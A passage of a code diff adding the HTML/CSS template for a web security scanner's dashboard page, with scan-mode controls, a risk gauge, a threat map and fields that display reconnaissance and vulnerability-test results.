@@ -1,0 +1,3326 @@
+{% extends 'base.html' %}
+
+{% block title %}Scanner Home - Cyber Security{% endblock %}
+{% block extra_head %}
+<style>
+    /* ═══════════════════════════════════════════════════════════════
+   HOME PAGE — ENHANCED VISUAL LAYER
+   Only adds/overrides visual styles. Zero layout/backend changes.
+═══════════════════════════════════════════════════════════════ */
+
+    /* ── Animated hero gradient behind scan panel ── */
+    .dashboard-grid>.panel:first-child {
+        background: linear-gradient(135deg,
+                rgba(6, 11, 35, 0.85) 0%,
+                rgba(8, 18, 52, 0.80) 50%,
+                rgba(4, 12, 38, 0.85) 100%);
+        border-color: rgba(96, 165, 250, 0.18);
+        box-shadow:
+            0 8px 48px rgba(0, 0, 0, 0.7),
+            0 0 0 1px rgba(96, 165, 250, 0.06),
+            inset 0 1px 0 rgba(255, 255, 255, 0.07),
+            inset 0 0 80px rgba(96, 165, 250, 0.02);
+    }
+
+    /* ── Scan mode badges — enhanced glow states ── */
+    .scan-mode-badge {
+        position: relative;
+        overflow: hidden;
+        border-width: 1px !important;
+    }
+
+    .scan-mode-badge::after {
+        content: '';
+        position: absolute;
+        inset: 0;
+        background: linear-gradient(135deg, rgba(255, 255, 255, 0.04) 0%, transparent 60%);
+        pointer-events: none;
+    }
+
+    .scan-mode-badge.light[style*="borderWidth: 2px"],
+    .scan-mode-badge.light[style*="border-width: 2px"] {
+        background: rgba(34, 211, 238, 0.09) !important;
+        border-color: rgba(34, 211, 238, 0.55) !important;
+        box-shadow: 0 0 24px rgba(34, 211, 238, 0.18), inset 0 0 20px rgba(34, 211, 238, 0.04) !important;
+    }
+
+    .scan-mode-badge.deep[style*="borderWidth: 2px"],
+    .scan-mode-badge.deep[style*="border-width: 2px"] {
+        background: rgba(167, 139, 250, 0.09) !important;
+        border-color: rgba(167, 139, 250, 0.55) !important;
+        box-shadow: 0 0 24px rgba(167, 139, 250, 0.18), inset 0 0 20px rgba(167, 139, 250, 0.04) !important;
+    }
+
+    /* ── URL input — premium feel ── */
+    #targetUrl {
+        font-size: 1.05rem !important;
+        letter-spacing: 0.02em;
+        color: #e2f0ff !important;
+    }
+
+    .input-group:focus-within #targetUrl {
+        color: #fff !important;
+    }
+
+    /* ── Coverage pills — micro shimmer ── */
+    .coverage-pill.enabled {
+        position: relative;
+        overflow: hidden;
+    }
+
+    .coverage-pill.enabled::after {
+        content: '';
+        position: absolute;
+        top: 0;
+        left: -100%;
+        width: 60%;
+        height: 100%;
+        background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.12), transparent);
+        animation: pill-shine 3s ease-in-out infinite;
+    }
+
+    @keyframes pill-shine {
+        0% {
+            left: -100%;
+        }
+
+        40%,
+        100% {
+            left: 150%;
+        }
+    }
+
+    /* ── Metric cards — depth enhancement ── */
+    .metric-card {
+        background: linear-gradient(135deg,
+                rgba(8, 14, 40, 0.7) 0%,
+                rgba(5, 10, 30, 0.85) 100%) !important;
+        border-color: rgba(99, 165, 250, 0.1) !important;
+    }
+
+    .metric-card::before {
+        content: '';
+        position: absolute;
+        top: 0;
+        left: 0;
+        right: 0;
+        height: 1px;
+        background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.08), transparent);
+    }
+
+    .card-https .metric-icon {
+        background: rgba(96, 165, 250, 0.08) !important;
+    }
+
+    .card-risk .metric-icon {
+        background: rgba(248, 113, 113, 0.08) !important;
+    }
+
+    .card-ports .metric-icon {
+        background: rgba(167, 139, 250, 0.08) !important;
+    }
+
+    /* ── INITIATE SCAN button — pulse ring ── */
+    #mainScanBtn {
+        position: relative;
+        background: linear-gradient(135deg, #1d4ed8 0%, #2563eb 40%, #0ea5e9 100%) !important;
+        box-shadow:
+            0 0 30px rgba(37, 99, 235, 0.5),
+            0 0 60px rgba(37, 99, 235, 0.15),
+            inset 0 1px 0 rgba(255, 255, 255, 0.14),
+            0 6px 24px rgba(0, 0, 0, 0.5) !important;
+        letter-spacing: 2.5px !important;
+        font-size: 0.88rem !important;
+    }
+
+    #mainScanBtn:hover {
+        background: linear-gradient(135deg, #2563eb 0%, #3b82f6 40%, #22d3ee 100%) !important;
+        box-shadow:
+            0 0 50px rgba(59, 130, 246, 0.65),
+            0 0 100px rgba(59, 130, 246, 0.2),
+            inset 0 1px 0 rgba(255, 255, 255, 0.18),
+            0 10px 40px rgba(0, 0, 0, 0.6) !important;
+        transform: translateY(-3px) !important;
+    }
+
+    /* Pulsing ring on scan button */
+    #mainScanBtn::after {
+        content: '';
+        position: absolute;
+        inset: -3px;
+        border-radius: 11px;
+        background: transparent;
+        border: 1px solid rgba(59, 130, 246, 0.4);
+        animation: scan-ring 2.5s ease-in-out infinite;
+        pointer-events: none;
+    }
+
+    @keyframes scan-ring {
+
+        0%,
+        100% {
+            opacity: 0.4;
+            transform: scale(1);
+        }
+
+        50% {
+            opacity: 0;
+            transform: scale(1.04);
+        }
+    }
+
+    /* ── Demo Scan button ── */
+    #mainScanBtn+button {
+        border-color: rgba(34, 211, 238, 0.25) !important;
+        color: rgba(34, 211, 238, 0.7) !important;
+        transition: all 0.25s !important;
+    }
+
+    #mainScanBtn+button:hover {
+        background: rgba(34, 211, 238, 0.06) !important;
+        border-color: rgba(34, 211, 238, 0.45) !important;
+        color: var(--c-cyan) !important;
+        box-shadow: 0 0 20px rgba(34, 211, 238, 0.12) !important;
+    }
+
+    /* ── Terminal / live logs ── */
+    #liveAnimationOverlay {
+        background: rgba(0, 2, 10, 0.95) !important;
+        border-color: rgba(96, 165, 250, 0.25) !important;
+        box-shadow:
+            inset 0 0 80px rgba(0, 0, 0, 0.9),
+            0 0 0 1px rgba(96, 165, 250, 0.06),
+            0 20px 60px rgba(0, 0, 0, 0.6) !important;
+    }
+
+    /* ── Stats grid panels ── */
+    #statsGrid .panel {
+        background: linear-gradient(135deg,
+                rgba(8, 14, 40, 0.6) 0%,
+                rgba(5, 8, 25, 0.75) 100%) !important;
+        border-color: rgba(255, 255, 255, 0.04) !important;
+        transition: all 0.3s cubic-bezier(0.22, 1, 0.36, 1) !important;
+    }
+
+    #statsGrid .panel:hover {
+        border-color: rgba(96, 165, 250, 0.15) !important;
+        transform: translateY(-4px) !important;
+        box-shadow: 0 20px 50px rgba(0, 0, 0, 0.6), 0 0 30px rgba(96, 165, 250, 0.06) !important;
+    }
+
+    /* ── Restore banner enhancement ── */
+    #cs_restore_banner {
+        background: linear-gradient(90deg,
+                rgba(96, 165, 250, 0.06) 0%,
+                rgba(167, 139, 250, 0.04) 100%) !important;
+        border-color: rgba(96, 165, 250, 0.22) !important;
+        backdrop-filter: blur(12px) !important;
+    }
+
+    /* ── Chart panel ── */
+    .chart-panel {
+        background: linear-gradient(160deg,
+                rgba(8, 14, 40, 0.7) 0%,
+                rgba(4, 8, 28, 0.85) 100%) !important;
+    }
+
+    /* ── Scan progress bar — neon glow ── */
+    .scan-progress-fill {
+        box-shadow: 0 0 16px rgba(96, 165, 250, 0.8), 0 0 32px rgba(96, 165, 250, 0.3) !important;
+    }
+
+    /* ── Vuln table rows ── */
+    .data-table tr:hover td {
+        background: rgba(96, 165, 250, 0.05) !important;
+    }
+
+    .data-table td {
+        border-bottom-color: rgba(255, 255, 255, 0.03) !important;
+    }
+
+    /* ── Panel hover accent line ── */
+    .panel:hover::before {
+        opacity: 0.7 !important;
+        background: linear-gradient(90deg,
+                transparent,
+                var(--c-cyan),
+                var(--c-blue),
+                var(--c-purple),
+                transparent) !important;
+    }
+
+    /* ── Severity badges enhancement ── */
+    .sev-badge.critical {
+        box-shadow: 0 0 12px rgba(255, 45, 85, 0.2);
+    }
+
+    .sev-badge.high {
+        box-shadow: 0 0 12px rgba(248, 113, 113, 0.15);
+    }
+
+    .sev-badge.medium {
+        box-shadow: 0 0 12px rgba(251, 191, 36, 0.12);
+    }
+
+    .sev-badge.low {
+        box-shadow: 0 0 12px rgba(16, 185, 129, 0.12);
+    }
+
+    /* ── h1 title enhancement ── */
+    .flicker {
+        filter: drop-shadow(0 0 20px rgba(96, 165, 250, 0.2));
+    }
+
+    /* ── AI explanation area ── */
+    #aiPanel .panel,
+    [id*="ai"] .panel {
+        border-color: rgba(167, 139, 250, 0.15) !important;
+        background: linear-gradient(135deg,
+                rgba(10, 8, 35, 0.8) 0%,
+                rgba(6, 5, 22, 0.9) 100%) !important;
+    }
+
+    @keyframes fadeInUp {
+        from {
+            opacity: 0;
+            transform: translateY(20px);
+        }
+
+        to {
+            opacity: 1;
+            transform: translateY(0);
+        }
+    }
+</style>
+{% endblock %}
+
+
+{% block content %}
+<div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 25px;">
+    <div>
+        <h1 class="flicker"
+            style="margin: 0; font-size: 2.2rem; background: linear-gradient(90deg, #fff, var(--neon-success)); background-clip: text; -webkit-background-clip: text; -webkit-text-fill-color: transparent;">
+            <i class="fa-solid fa-satellite-dish"></i> Target Acquisition Dashboard
+        </h1>
+        <p style="color: var(--text-muted); margin-top: 5px; margin-bottom: 0;">Configure target parameters and
+            initialize active reconnaissance.</p>
+    </div>
+</div>
+<!-- Main Home Content -->
+<div class="dashboard-grid" id="mainDashboard">
+
+    <!-- Restore Banner (shown when previous scan data exists) -->
+    <div id="cs_restore_banner">
+        <i class="fa-solid fa-clock-rotate-left" style="color:var(--neon-blue);"></i>
+        <span id="cs_restore_msg">Previous scan available</span>
+        <button class="restore-btn" onclick="window.csRestoreLastScan()"><i class="fa-solid fa-bolt"></i> RESTORE LAST
+            SCAN</button>
+    </div>
+
+    <!-- Scan Input Panel -->
+    <div class="panel" style="grid-column: 1 / 2; margin-top: 0;">
+        <h2 class="panel-title">Scan Website</h2>
+        <form id="scanForm" method="POST">
+            <!-- URL Input -->
+            <div class="input-group" style="margin-bottom: 12px;">
+                <i class="fa-solid fa-globe" style="color:var(--neon-blue);"></i>
+                <input type="url" id="targetUrl" name="url" placeholder="https://example.com" required
+                    autocomplete="off" value="{{ result.url if result else '' }}" style="font-size:1rem;">
+            </div>
+
+            <!-- Scan Mode Toggle (pentest-tools style) -->
+            <input type="hidden" id="scanMode" name="scan_mode" value="light">
+            <div style="display:flex; gap:8px; margin-bottom:14px;">
+                <button type="button" id="modeLightBtn" onclick="setScanMode('light')" class="scan-mode-badge light"
+                    style="flex:1; justify-content:center; padding:10px;">
+                    <i class="fa-solid fa-bolt"></i> LIGHT SCAN
+                    <span style="font-size:0.65rem; display:block; font-weight:400; opacity:0.7; margin-top:1px;">~30s ·
+                        Recon + CVE</span>
+                </button>
+                <button type="button" id="modeDeepBtn" onclick="setScanMode('deep')" class="scan-mode-badge deep"
+                    style="flex:1; justify-content:center; padding:10px; border-width:2px;">
+                    <i class="fa-solid fa-microchip"></i> DEEP SCAN
+                    <span style="font-size:0.65rem; display:block; font-weight:400; opacity:0.7; margin-top:1px;">~3–5m
+                        · Full exploit</span>
+                </button>
+            </div>
+
+            <!-- Coverage pills for selected mode -->
+            <div id="coverageHints" style="margin-bottom:14px; display:flex; flex-wrap:wrap; gap:5px;">
+                <span class="coverage-pill enabled">Fingerprint</span>
+                <span class="coverage-pill enabled">CVE Lookup</span>
+                <span class="coverage-pill enabled">SSL/TLS</span>
+                <span class="coverage-pill enabled">DNS</span>
+                <span id="covDeep1" class="coverage-pill disabled">SQLi</span>
+                <span id="covDeep2" class="coverage-pill disabled">XSS</span>
+                <span id="covDeep3" class="coverage-pill disabled">Dir Fuzz</span>
+                <span id="covDeep4" class="coverage-pill disabled">Subdomains</span>
+            </div>
+
+            <!-- Scan progress track (shown during scan) -->
+            <div id="scanProgressTrack" class="scan-progress-track" style="display:none;">
+                <div id="scanProgressFill" class="scan-progress-fill" style="width:0%;"></div>
+            </div>
+
+            <button type="submit" id="mainScanBtn" class="btn-scan"
+                style="width: 100%; height: 50px; font-size: 1rem; letter-spacing: 2px; margin-bottom: 10px;">
+                <i class="fa-solid fa-radiation"></i> INITIATE SCAN
+            </button>
+            <button type="button" id="stopScanBtn" onclick="stopActiveScan()"
+                style="display:none; width:100%; height:42px; font-size:0.88rem; letter-spacing:1.5px; margin-bottom:10px; background:rgba(248,113,113,0.1); border:1px solid var(--neon-danger); color:var(--neon-danger); border-radius:6px; cursor:pointer;">
+                <i class="fa-solid fa-stop-circle"></i> STOP SCAN
+            </button>
+            <button type="button" onclick="runDemoScan()" class="btn-scan"
+                style="width:100%; height:42px; font-size:0.88rem; letter-spacing:1.5px; margin-bottom:14px; background:rgba(6,182,212,0.08); border:1px solid var(--neon-cyan); color:var(--neon-cyan);">
+                <i class="fa-solid fa-flask"></i> DEMO SCAN (Mock Data)
+            </button>
+
+            <div id="proxy_status_badge"
+                style="margin-bottom:12px; font-size:0.75rem; display:none; align-items:center; gap:8px; color:var(--neon-blue);">
+                <i class="fa-solid fa-shield-halved"></i> <span>Proxy: <b id="proxy_badge_val">OFF</b></span>
+            </div>
+            <div class="input-group" style="opacity:0.7;">
+                <i class="fa-solid fa-network-wired"></i>
+                <input type="text" id="proxyUrl" name="proxy" placeholder="Proxy: http://127.0.0.1:8080"
+                    autocomplete="off" style="font-size:0.85em;">
+            </div>
+        </form>
+
+        <!-- System Metrics / Live Terminal Area -->
+        <div id="dynamicProgressArea" style="margin-top: 25px;">
+            {% if not result %}
+            <!-- System Metrics (Default) -->
+            <div id="statsGrid" style="display: grid; grid-template-columns: repeat(2, 1fr); gap: 15px;">
+                <div class="panel"
+                    style="background: rgba(0,0,0,0.4); text-align: center; padding: 15px; border-color: rgba(255,255,255,0.05); animation-delay: 0.7s;">
+                    <i class="fa-solid fa-bolt"
+                        style="color: var(--neon-warning); font-size: 1.5rem; margin-bottom: 10px;"></i>
+                    <h3 style="margin:0; font-size: 2rem; color: #fff;">{{ stats.total_scans }}</h3>
+                    <p style="margin:0; font-size: 0.8rem; color: var(--text-muted); text-transform: uppercase;">Scans
+                        Performed</p>
+                </div>
+                <div class="panel"
+                    style="background: rgba(0,0,0,0.4); text-align: center; padding: 15px; border-color: rgba(255,255,255,0.05); animation-delay: 0.8s;">
+                    <i class="fa-solid fa-bug"
+                        style="color: var(--neon-danger); font-size: 1.5rem; margin-bottom: 10px;"></i>
+                    <h3 style="margin:0; font-size: 2rem; color: #fff;">{{ stats.total_vulns }}</h3>
+                    <p style="margin:0; font-size: 0.8rem; color: var(--text-muted); text-transform: uppercase;">
+                        Vulnerabilities Found</p>
+                </div>
+                <div class="panel"
+                    style="background: rgba(0,0,0,0.4); text-align: center; padding: 15px; border-color: rgba(255,255,255,0.05); animation-delay: 0.9s;">
+                    <i class="fa-solid fa-database"
+                        style="color: var(--neon-blue); font-size: 1.5rem; margin-bottom: 10px;"></i>
+                    <h3 style="margin:0; font-size: 2rem; color: #fff;">{{ stats.cve_count }}</h3>
+                    <p style="margin:0; font-size: 0.8rem; color: var(--text-muted); text-transform: uppercase;">CVEs
+                        Indexed</p>
+                </div>
+                <div class="panel"
+                    style="background: rgba(0,0,0,0.4); text-align: center; padding: 15px; border-color: rgba(255,255,255,0.05); animation-delay: 1.0s;">
+                    <i class="fa-solid fa-server"
+                        style="color: var(--neon-success); font-size: 1.5rem; margin-bottom: 10px;"></i>
+                    <h3 style="margin:0; font-size: 2rem; color: #fff;">{{ stats.status }}</h3>
+                    <p style="margin:0; font-size: 0.8rem; color: var(--text-muted); text-transform: uppercase;">System
+                        Status</p>
+                </div>
+            </div>
+            {% endif %}
+
+            <!-- Enhanced Live Loading Terminal (Visible during scan) -->
+            <div id="liveAnimationOverlay" style="display: none; animation: fadeInWindow 0.5s ease-out;">
+                <div class="terminal terminal-flicker"
+                    style="border-color: var(--neon-blue); min-height: 280px; background: rgba(0, 10, 30, 0.9);">
+                    <div class="scanning-bar blink">
+                        <i class="fa-solid fa-microchip" style="margin-right: 10px;"></i>
+                        SYSTEM STATUS: ACTIVE SCAN ENGINE RUNNING...
+                    </div>
+                    <div id="liveLogs"
+                        style="margin-top: 15px; font-family: var(--font-mono); font-size: 0.85rem; color: #a1a1aa; display: flex; flex-direction: column; gap: 8px;">
+                        <!-- Live logic will stream here -->
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Risk Gauge Panel -->
+    <div class="panel chart-panel" style="grid-column: 2 / 3; grid-row: 1 / 2; position: relative; z-index: 20;">
+        <h2 class="panel-title">
+            <i class="fa-solid fa-gauge-high" style="color:var(--c-purple);"></i> Risk Gauge
+        </h2>
+
+        <div class="chart-wrapper">
+            {# Awaiting placeholder #}
+            <div id="awaitingScore" {% if result %}style="display:none;" {% endif %}>
+                <i class="fa-solid fa-crosshairs" style="font-size:1.6rem; opacity:0.3;"></i>
+                <span>Awaiting Scan</span>
+            </div>
+
+            {# Chart container — always in DOM, hidden when no result #}
+            <div id="chartContainer" {% if not result %}style="display:none;" {% endif %}>
+                <canvas id="riskChart" width="200" height="200"></canvas>
+                <div class="chart-inner">
+                    <span id="scoreText" class="score">{{ result.security_score if result else '' }}</span>
+                    <span id="riskLevelText"
+                        class="level risk-{{ result.risk.capitalize() if result and result.risk else '' }}">
+                        {{ result.risk if result else '' }}
+                    </span>
+                </div>
+            </div>
+
+            <div class="gauge-subtitle" id="gaugeSubtitle">
+                {% if result %}Security Score — {{ result.security_score }}/100{% else %}Run a scan to see results{%
+                endif %}
+            </div>
+        </div>
+
+        {# Severity breakdown bars #}
+        <div id="scoreBreakdown" class="score-breakdown" {% if not result %}style="display:none;" {% endif %}>
+            {% if result %}
+            {% set vulns = result.vulnerability_results or [] %}
+            {% set total_n = vulns | length %}
+            {% for sev_name, sev_cls, sev_var in [
+            ('CRITICAL','fill-critical','var(--sev-crit)'),
+            ('HIGH','fill-high','var(--sev-high)'),
+            ('MEDIUM','fill-medium','var(--sev-med)'),
+            ('LOW','fill-low','var(--sev-low)'),
+            ] %}
+            {% set cnt = vulns | selectattr('severity','equalto',sev_name) | list | length %}
+            {% if cnt > 0 %}
+            <div class="breakdown-row">
+                <span class="breakdown-label" style="color:{{ sev_var }};">{{ sev_name[:4] }}</span>
+                <span class="breakdown-count" style="color:{{ sev_var }};">{{ cnt }}</span>
+                <div class="breakdown-bar-bg">
+                    <div class="breakdown-bar-fill {{ sev_cls }}"
+                        style="width:{{ ((cnt / total_n * 100) | int) if total_n else 0 }}%;"></div>
+                </div>
+            </div>
+            {% endif %}
+            {% endfor %}
+            {% endif %}
+        </div>
+
+        <div class="chart-legend">
+            <span><span class="dot dot-low"></span> Safe</span>
+            <span><span class="dot dot-med"></span> Risk</span>
+            <span><span class="dot dot-high"></span> Critical</span>
+        </div>
+    </div>
+
+    <!-- Threat Connectivity Map — Fix for 'Infinite Height' loop -->
+    <div class="panel"
+        style="grid-column: 3 / 4; grid-row: 1 / 4; display:flex; flex-direction:column; gap:0; max-height: 100%;">
+        <h2 class="panel-title" style="display:flex; justify-content:space-between; align-items:center; width:100%; margin:0 0 10px 0;">
+            <span><i class="fa-solid fa-diagram-project" style="color: var(--neon-blue); margin-right: 8px;"></i> Threat Map</span>
+            <button type="button" id="threatMapToggle" onclick="toggleThreatMap()" style="background:rgba(16,185,129,0.1); border:1px solid var(--neon-green); border-radius:4px; color:var(--neon-green); font-size:0.68rem; padding:3px 10px; cursor:pointer; font-family:var(--font-mono); font-weight:bold; letter-spacing:0.5px; transition:all 0.2s;">
+                ON
+            </button>
+        </h2>
+        <div id="threatMap"
+            style="width: 100%; height: 400px; background: rgba(0,0,0,0.2); border-radius: 8px; border: 1px solid rgba(59,130,246,0.1); position:relative; overflow: hidden; display: block;">
+            <div id="threatMapIdle"
+                style="display: flex; align-items: center; justify-content: center; height: 100%; color: rgba(255,255,255,0.1); font-family: var(--font-mono); flex-direction: column; gap: 10px;">
+                <i class="fa-solid fa-circle-nodes" style="font-size:2rem; opacity:0.15;"></i>
+                <span>[ TOPOLOGY_IDLE ]</span>
+            </div>
+        </div>
+        <div style="display:flex; justify-content:space-between; align-items:center; margin-top:10px;">
+            <p style="font-size: 0.72rem; color: var(--text-muted); margin: 0; font-style: italic;">
+                Asset topology, subdomains &amp; vulnerability graph
+            </p>
+            <div id="threatMapLegend" style="display:none; gap:8px; font-size:0.7rem; font-family:var(--font-mono);">
+                <span style="color:var(--neon-blue);">● Host</span>
+                <span style="color:#ef4444;">★ Vuln</span>
+                <span style="color:#10b981;">◆ Service</span>
+            </div>
+        </div>
+
+        <!-- Phase 2 Action Buttons (always in DOM; shown/populated by JS after scan or Jinja on load) -->
+        <div id="p2ActionButtons"
+            style="margin-top:14px; display:{% if result and result.scan_id %}flex{% else %}none{% endif %}; flex-direction:column; gap:8px;">
+            <a id="p2_topology_link"
+                href="{% if result and result.scan_id %}/topology/{{ result.scan_id }}{% else %}#{% endif %}"
+                style="display:flex; align-items:center; justify-content:center; gap:8px; background:rgba(0,212,255,0.08); border:1px solid rgba(0,212,255,0.25); color:var(--neon-blue); padding:10px; border-radius:5px; text-decoration:none; font-size:0.82rem; letter-spacing:1px; font-family:var(--font-mono); transition:background 0.2s;"
+                onmouseover="this.style.background='rgba(0,212,255,0.18)'"
+                onmouseout="this.style.background='rgba(0,212,255,0.08)'">
+                <i class="fa-solid fa-circle-nodes"></i> FULL TOPOLOGY GRAPH
+            </a>
+            <a id="p2_pdf_link"
+                href="{% if result and result.scan_id %}/generate_report/{{ result.scan_id }}{% else %}#{% endif %}"
+                style="display:flex; align-items:center; justify-content:center; gap:8px; background:rgba(121,40,202,0.08); border:1px solid rgba(121,40,202,0.3); color:#a855f7; padding:10px; border-radius:5px; text-decoration:none; font-size:0.82rem; letter-spacing:1px; font-family:var(--font-mono); transition:background 0.2s;"
+                onmouseover="this.style.background='rgba(121,40,202,0.18)'"
+                onmouseout="this.style.background='rgba(121,40,202,0.08)'">
+                <i class="fa-solid fa-file-pdf"></i> EXECUTIVE PDF REPORT
+            </a>
+            <button id="monitorBtn" onclick="addToMonitor(P2_SCAN_URL || '')"
+                style="display:flex; align-items:center; justify-content:center; gap:8px; background:rgba(48,209,88,0.08); border:1px solid rgba(48,209,88,0.25); color:#30d158; padding:10px; border-radius:5px; font-size:0.82rem; letter-spacing:1px; font-family:var(--font-mono); cursor:pointer; width:100%; transition:background 0.2s;"
+                onmouseover="this.style.background='rgba(48,209,88,0.18)'"
+                onmouseout="this.style.background='rgba(48,209,88,0.08)'">
+                <i class="fa-solid fa-satellite-dish"></i> ADD TO MONITOR WATCHLIST
+            </button>
+            <button id="attackChainBtn" onclick="triggerAttackChainAnalysis()"
+                style="display:flex; align-items:center; justify-content:center; gap:8px; background:rgba(255,45,85,0.08); border:1px solid rgba(255,45,85,0.35); color:#ff2d55; padding:10px; border-radius:5px; font-size:0.82rem; letter-spacing:1px; font-family:var(--font-mono); cursor:pointer; width:100%; transition:all 0.2s; position:relative; overflow:hidden;"
+                onmouseover="this.style.background='rgba(255,45,85,0.18)'; this.style.boxShadow='0 0 18px rgba(255,45,85,0.25)'"
+                onmouseout="this.style.background='rgba(255,45,85,0.08)'; this.style.boxShadow='none'">
+                <i class="fa-solid fa-link"></i> AUTOMATED ATTACK CHAIN ANALYSIS
+            </button>
+        </div>
+    </div>
+
+    <!-- Terminal Output Panel (Dynamic/Static) -->
+    <div class="panel" id="terminalPanel" style="grid-column: 1 / 3; grid-row: 2 / 3;">
+        <div id="resultsContent" style="{% if not result %}display:none;{% endif %}">
+            <div style="display: flex; justify-content: flex-end; margin-bottom: 10px;">
+                <button onclick="downloadJSON()" class="btn-scan"
+                    style="background: rgba(168, 85, 247, 0.2); border: 1px solid var(--neon-purple); padding: 5px 15px; font-size: 0.85em; cursor: pointer; color: #fff; border-radius: 4px; transition: all 0.3s ease;"><i
+                        class="fa-solid fa-download"></i> Export JSON Report</button>
+            </div>
+            <div id="scanDataStorage" data-scan-info='{{ result|tojson|safe }}' style="display:none;"></div>
+            <script>
+                function downloadJSON() {
+                    const el = document.getElementById("scanDataStorage");
+                    let scanData = {};
+                    if (el && el.getAttribute("data-scan-info")) {
+                        scanData = JSON.parse(el.getAttribute("data-scan-info"));
+                    }
+                    const dataStr = "data:text/json;charset=utf-8," + encodeURIComponent(JSON.stringify(scanData, null, 2));
+                    const dlAnchorElem = document.createElement('a');
+                    dlAnchorElem.setAttribute("href", dataStr);
+                    dlAnchorElem.setAttribute("download", "advanced_scan_" + new Date().getTime() + ".json");
+                    dlAnchorElem.click();
+                }
+            </script>
+            <div class="terminal" style="word-break: break-all; overflow-x: hidden;">
+                <div class="scanning-bar">
+                    > Analysis complete for: <span style="color:#fff; margin-left:5px;">{{ result.url }}</span>
+                </div>
+                <p><span class="term-label">HOST_IP::</span> <span id="res_ip" class="term-val">{{ result.ip }}</span>
+                </p>
+                <p><span class="term-label">HTTP_STATUS::</span> <span id="res_status" class="term-val">{{ result.status
+                        }}{% if result %} ({{ result.response_time }}s){% endif %}</span></p>
+                <p><span class="term-label">SERVER_TECH::</span> <span id="res_tech" class="term-val">{{ result.server
+                        }} / {{ result.technology }}</span></p>
+                <p><span class="term-label">SECURITY_HEADERS::</span> <span id="res_security" class="term-val">{{
+                        result.security }}</span></p>
+                <p><span class="term-label">SSL_ISSUER::</span> <span id="res_ssl_issuer" class="term-val">{{
+                        result.ssl_issuer }}</span></p>
+                <p><span class="term-label">SSL_EXPIRE::</span> <span id="res_ssl_expiry" class="term-val">{{
+                        result.ssl_expiry }}</span></p>
+                <p><span class="term-label">HTTPS_REDIRECT::</span> <span id="res_redirect" class="term-val">{{
+                        result.redirect_https }}</span></p>
+                <p><span class="term-label">WAF_FIREWALL::</span> <span id="res_waf" class="term-val"
+                        style="color:var(--neon-purple);">{{ result.waf }}</span></p>
+                <p><span class="term-label">COOKIES_SECURED::</span> <span id="res_cookies" class="term-val">{{
+                        result.cookies_secure }}</span></p>
+                <p><span class="term-label">TLS_VERSION::</span> <span id="res_tls" class="term-val">{{ result.tls
+                        }}</span></p>
+                <p><span class="term-label">DNS_A_RECORDS::</span> <br><span id="res_dns" class="term-val">{{
+                        result.dns_records }}</span></p>
+                <p><span class="term-label">CMS_DETECTED::</span> <span id="res_cms" class="term-val"
+                        style="color:var(--neon-blue);">{{ result.cms_info }}</span></p>
+
+                <div class="scanning-bar"
+                    style="margin-top: 15px; border-top: 1px dashed rgba(59,130,246,0.3); border-bottom:none; padding-top:10px;">
+                    > ADVANCED RECONNAISSANCE <i class="fa-solid fa-satellite-dish"
+                        style="color: var(--neon-blue); margin-left: 5px;"></i>
+                </div>
+                <p><span class="term-label">SUBDOMAINS::</span> <br>
+                    <span id="res_subdomains" class="term-val"
+                        style="font-size: 0.9em; display:block; padding-left: 10px;">
+                        {% if result.subdomains %}
+                        {% for sub in result.subdomains %}
+                        - {{ sub }}<br>
+                        {% endfor %}
+                        {% else %}
+                        None Found
+                        {% endif %}
+                    </span>
+                </p>
+
+                <p><span class="term-label">SENSITIVE_FILES_FUZZED::</span> <br>
+                    <span id="res_fuzzed" class="term-val text-danger"
+                        style="font-size: 0.9em; display:block; padding-left: 10px;">
+                        {% if result.fuzzed_files %}
+                        {% for file in result.fuzzed_files %}
+                        - {{ file }}<br>
+                        {% endfor %}
+                        {% else %}
+                        None Found
+                        {% endif %}
+                    </span>
+                </p>
+
+                <div class="scanning-bar"
+                    style="margin-top: 15px; border-top: 1px dashed rgba(59,130,246,0.3); border-bottom:none; padding-top:10px;">
+                    > SPIDER BOT RESULTS <i class="fa-solid fa-spider"
+                        style="color: var(--neon-blue); margin-left: 5px;"></i>
+                </div>
+                <p><span class="term-label">PAGES_EXAMINED::</span> <span id="res_crawled_pages" class="term-val">{{
+                        result.crawler_data.crawled_pages if result.crawler_data else 0 }}</span></p>
+                <p><span class="term-label">DISCOVERED_LINKS::</span> <br>
+                    <span id="res_endpoints" class="term-val"
+                        style="font-size: 0.85em; display:block; padding-left: 10px; max-height: 150px; overflow-y: auto;">
+                        {% if result.crawler_data and result.crawler_data.endpoints %}
+                        {% for endpoint in result.crawler_data.endpoints %}
+                        - {{ endpoint }}<br>
+                        {% endfor %}
+                        {% else %}
+                        No Internal Links Found
+                        {% endif %}
+                    </span>
+                </p>
+                <p><span class="term-label">GET/POST_PARAMETERS::</span> <span id="res_params" class="term-val"
+                        style="color:var(--neon-purple);">
+                        {% if result.crawler_data and result.crawler_data.parameters %}
+                        {{ result.crawler_data.parameters | join(', ') }}
+                        {% else %}
+                        None Detected
+                        {% endif %}
+                    </span></p>
+
+                <div class="scanning-bar"
+                    style="margin-top: 15px; border-top: 1px dashed rgba(59,130,246,0.3); border-bottom:none; padding-top:10px;">
+                    > AUTHENTICATION TESTER <i class="fa-solid fa-key"
+                        style="color: var(--neon-blue); margin-left: 5px;"></i>
+                </div>
+                <p><span class="term-label">DEFAULT_CREDS_FOUND::</span> <br>
+                    <span id="res_auth" class="term-val text-danger"
+                        style="font-size: 0.9em; display:block; padding-left: 10px;">
+                        {% if result.auth_creds %}
+                        {% for u, p in result.auth_creds %}
+                        - [VULNERABLE] User: {{ u }} | Pass: {{ p }}<br>
+                        {% endfor %}
+                        {% else %}
+                        <span style="color:var(--neon-green)">None Detected</span>
+                        {% endif %}
+                    </span>
+                </p>
+
+                <div class="scanning-bar"
+                    style="margin-top: 15px; border-top: 1px dashed rgba(59,130,246,0.3); border-bottom:none; padding-top:10px;">
+                    > FILE UPLOAD TESTER <i class="fa-solid fa-file-arrow-up"
+                        style="color: var(--neon-blue); margin-left: 5px;"></i>
+                </div>
+                <p><span class="term-label">FORM_DETECTED::</span> <span id="res_upload_form" class="term-val" {% if
+                        result.file_upload_data and result.file_upload_data.form_found
+                        %}style="color: var(--neon-purple)" {% else %}style="color: var(--neon-green)" {% endif %}>{{
+                        "Yes" if result.file_upload_data and
+                        result.file_upload_data.form_found else "No" }}</span></p>
+                <p><span class="term-label">BYPASS_VULNERABLE::</span> <br>
+                    <span id="res_upload_bypass"
